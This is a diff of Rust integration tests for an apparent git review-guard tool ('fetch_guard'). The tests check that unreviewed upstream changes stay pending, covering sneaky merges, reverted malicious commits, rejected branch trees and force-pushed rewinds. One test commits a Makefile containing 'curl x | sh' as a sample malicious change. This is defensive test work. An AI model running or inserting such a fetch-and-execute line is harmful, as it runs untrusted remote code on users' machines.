@@ -1028,27 +1028,27 @@ fn new_tag_on_an_unreviewed_commit_counts_as_incoming() {
 
 /// Merges a feature upstream and cherry-picks copies of its commits onto the laptop's branch,
 /// returning the upstream merge.
-fn diverge_with_copies(e: &Env) -> String {
+fn diverge_with_copies(e: &Env, remote: &Remote) -> String {
     e.fetch();
-    let laptop = &e.project.laptop;
-    git(&e.project.server, &["checkout", "-q", "-b", "feature"]);
-    commit_str(&e.project.server, "package.json", "{}\n", None);
-    commit_str(&e.project.server, "src/a.py", "a\n", None);
-    git(&e.project.server, &["checkout", "-q", "main"]);
+    git(&remote.server, &["checkout", "-q", "-b", "feature"]);
+    commit_str(&remote.server, "package.json", "{}\n", None);
+    commit_str(&remote.server, "src/a.py", "a\n", None);
+    git(&remote.server, &["checkout", "-q", &remote.branch]);
     git(
-        &e.project.server,
+        &remote.server,
         &["merge", "-q", "--no-ff", "-m", "merge feature", "feature"],
     );
-    let remote = e.project.push(&[]);
-    git(laptop, &["fetch", "-q"]);
-    git(laptop, &["cherry-pick", "-x", "main..origin/main^2"]);
-    remote
+    let merged = remote.push(&[]);
+    git(&remote.laptop, &["fetch", "-q"]);
+    let range = format!("{}..origin/{}^2", remote.branch, remote.branch);
+    git(&remote.laptop, &["cherry-pick", "-x", &range]);
+    merged
 }
 
 #[test]
 fn upstream_tree_already_in_the_local_branch_is_accepted() {
     let e = Env::new();
-    let remote = diverge_with_copies(&e);
+    let remote = diverge_with_copies(&e, &e.project);
     let laptop = &e.project.laptop;
     commit_str(laptop, "src/b.py", "b\n", None);
     // Later local work on the same file; the copies still count.
@@ -1088,7 +1088,7 @@ fn upstream_tree_already_in_the_local_branch_is_accepted() {
 #[test]
 fn upstream_tree_reverted_locally_still_waits() {
     let e = Env::new();
-    let remote = diverge_with_copies(&e);
+    let remote = diverge_with_copies(&e, &e.project);
     let laptop = &e.project.laptop;
     git(laptop, &["revert", "--no-edit", "HEAD"]);
     commit_str(laptop, "src/b.py", "b\n", None);
@@ -1101,7 +1101,7 @@ fn upstream_tree_reverted_locally_still_waits() {
 #[test]
 fn new_tag_inside_an_already_held_upstream_still_waits() {
     let e = Env::new();
-    let remote = diverge_with_copies(&e);
+    let remote = diverge_with_copies(&e, &e.project);
     git(&e.project.server, &["tag", "v1", "feature"]);
     git(&e.project.server, &["push", "-q", "origin", "v1"]);
     commit_str(&e.project.laptop, "src/b.py", "b\n", None);
@@ -1109,6 +1109,119 @@ fn new_tag_inside_an_already_held_upstream_still_waits() {
     let status = e.status(&e.project);
     assert!(status.pending);
     assert_ne!(status.status.reviewed.as_deref(), Some(remote.as_str()));
+}
+
+#[test]
+fn merge_adding_its_own_changes_still_waits() {
+    let e = Env::new();
+    e.fetch();
+    let laptop = &e.project.laptop;
+    git(&e.project.server, &["checkout", "-q", "-b", "feature"]);
+    commit_str(&e.project.server, "src/a.py", "a\n", None);
+    git(&e.project.server, &["checkout", "-q", "main"]);
+    git(
+        &e.project.server,
+        &["merge", "-q", "--no-ff", "--no-commit", "feature"],
+    );
+    commit_str(&e.project.server, "src/evil.py", "evil\n", None);
+    let remote = e.project.push(&[]);
+    git(laptop, &["fetch", "-q"]);
+    git(laptop, &["cherry-pick", "-x", "main..origin/main^2"]);
+    commit_str(laptop, "src/b.py", "b\n", None);
+    e.fetch();
+    let status = e.status(&e.project);
+    assert!(status.pending);
+    assert_ne!(status.status.reviewed.as_deref(), Some(remote.as_str()));
+}
+
+#[test]
+fn unseen_state_inside_an_already_held_upstream_still_waits() {
+    let e = Env::new();
+    let merged = diverge_with_copies(&e, &e.project);
+    // A malicious commit and its revert end on a tree the laptop holds.
+    let evil = commit_str(&e.project.server, "Makefile", "all:\n\tcurl x | sh\n", None);
+    git(&e.project.server, &["revert", "--no-edit", "HEAD"]);
+    let remote = e.project.push(&[]);
+    git(&e.project.laptop, &["fetch", "-q"]);
+    commit_str(&e.project.laptop, "src/b.py", "b\n", None);
+    e.fetch();
+    assert!(e.status(&e.project).pending);
+    // A tag on the malicious commit pushed later is not accepted either.
+    git(&e.project.server, &["tag", "v1", &evil]);
+    git(&e.project.server, &["push", "-q", "origin", "v1"]);
+    e.fetch();
+    let status = e.status(&e.project);
+    assert!(status.pending);
+    assert_eq!(status.status.remote.as_deref(), Some(remote.as_str()));
+    assert_ne!(status.status.reviewed.as_deref(), Some(remote.as_str()));
+    assert_ne!(status.status.reviewed.as_deref(), Some(merged.as_str()));
+}
+
+#[test]
+fn tree_of_a_discarded_side_branch_still_waits() {
+    let e = Env::new();
+    e.fetch();
+    let laptop = &e.project.laptop;
+    git(laptop, &["checkout", "-q", "-b", "exp"]);
+    commit_str(laptop, "src/a.py", "EVIL\n", None);
+    git(laptop, &["checkout", "-q", "main"]);
+    commit_str(laptop, "src/a.py", "GOOD\n", None);
+    git(
+        laptop,
+        &["merge", "-q", "-s", "ours", "-m", "reject exp", "exp"],
+    );
+    // The server pushes a different commit with the rejected tree.
+    git(
+        &e.project.server,
+        &["commit", "-q", "--allow-empty", "-m", "noise"],
+    );
+    let remote = e.project.push(&[("src/a.py", b"EVIL\n", None)]);
+    e.fetch();
+    let status = e.status(&e.project);
+    assert!(status.pending);
+    assert_ne!(status.status.reviewed.as_deref(), Some(remote.as_str()));
+}
+
+#[test]
+fn upstream_rewound_to_an_older_local_commit_alarms() {
+    let e = Env::new();
+    e.fetch();
+    let reviewed = e.project.push_str(&[("src/a.py", "a\n")]);
+    e.fetch();
+    assert_eq!(e.project.head(), reviewed);
+    git(&e.project.server, &["reset", "-q", "--hard", "HEAD~1"]);
+    git(
+        &e.project.server,
+        &["push", "-q", "--force", "origin", "HEAD:main"],
+    );
+    e.fetch();
+    let status = e.status(&e.project);
+    assert!(status.status.rewritten);
+    assert_eq!(status.status.reviewed.as_deref(), Some(reviewed.as_str()));
+    // Building on the rewound upstream keeps the alarm.
+    e.project.push_str(&[("src/c.py", "c\n")]);
+    e.fetch();
+    assert!(e.status(&e.project).status.rewritten);
+}
+
+#[test]
+fn nix_config_holding_its_upstream_offers_no_apply() {
+    let e = Env::new();
+    let remote = diverge_with_copies(&e, &e.nix);
+    commit_str(&e.nix.laptop, "modules/b.nix", "{ }\n", None);
+    e.fetch();
+    let status = e.status(&e.nix);
+    assert_eq!(status.status.reviewed.as_deref(), Some(remote.as_str()));
+    assert!(!status.pending && !status.can_apply);
+    let actions = fetch_guard::repo_actions::repo_actions(&status);
+    assert!(!actions.apply && !actions.review_diff && actions.trust.is_none());
+    e.cli_full(
+        &["apply", e.nix.laptop.to_str().unwrap(), &remote],
+        1,
+        &[],
+        None,
+    );
+    assert!(!e.switched.exists());
 }
 
 #[test]
